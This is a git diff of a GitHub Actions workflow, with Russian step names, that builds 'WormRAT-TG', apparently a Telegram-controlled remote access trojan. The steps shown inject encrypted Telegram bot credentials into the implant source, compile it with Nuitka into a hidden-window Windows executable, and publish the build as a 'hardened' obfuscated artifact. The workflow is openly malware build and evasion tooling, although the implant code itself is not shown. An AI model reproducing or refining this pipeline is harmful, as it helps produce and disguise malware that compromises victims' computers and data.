@@ -46,7 +46,7 @@ jobs:
           name: WormRAT-TG-win64
           path: out/WormRAT-TG.exe
 
-  build-obfuscated:
+  build-nuitka-hardened:
     runs-on: windows-latest
     steps:
       - uses: actions/checkout@v4
@@ -60,25 +60,25 @@ jobs:
         run: |
           python -m pip install --upgrade pip
           pip install -r implant/requirements.txt
-          pip install pyinstaller pyarmor
+          pip install nuitka
 
       - name: Шифрование настроек
         env:
           WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
           WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
         run: |
-          python -c "import os; from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('implant/enc.py','w',encoding='utf-8').write(data)"
+          python -c "import os; from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('build_tmp/implant_enc.py','w',encoding='utf-8').write(data)"
 
-      - name: Обфускация PyArmor
+      - name: Сборка exe (Nuitka, hardened)
         run: |
-          pyarmor gen -O dist_obf implant/enc.py
+          python -m nuitka --onefile --standalone --windows-console-mode=disable --output-dir=dist_hard --output-filename=WormRAT-TG-Obf.exe --remove-output --assume-yes-for-downloads --lto=yes --python-flag=no_docstrings,no_asserts build_tmp/implant_enc.py
 
-      - name: Сборка exe из обфусцированного
+      - name: Подготовка артефактов
         run: |
-          pyinstaller --onefile --noconsole --distpath dist_obf_exe --workpath build_obf --specpath build_obf dist_obf/enc.py
-          move dist_obf_exe\enc.exe dist_obf_exe\WormRAT-TG-Obf.exe
+          mkdir out_hard
+          copy dist_hard\WormRAT-TG-Obf.exe out_hard\WormRAT-TG-Obf.exe
 
       - uses: actions/upload-artifact@v4
         with:
-          name: WormRAT-TG-win64-obfuscated
-          path: dist_obf_exe/WormRAT-TG-Obf.exe
+          name: WormRAT-TG-win64-hardened
+          path: out_hard/WormRAT-TG-Obf.exe
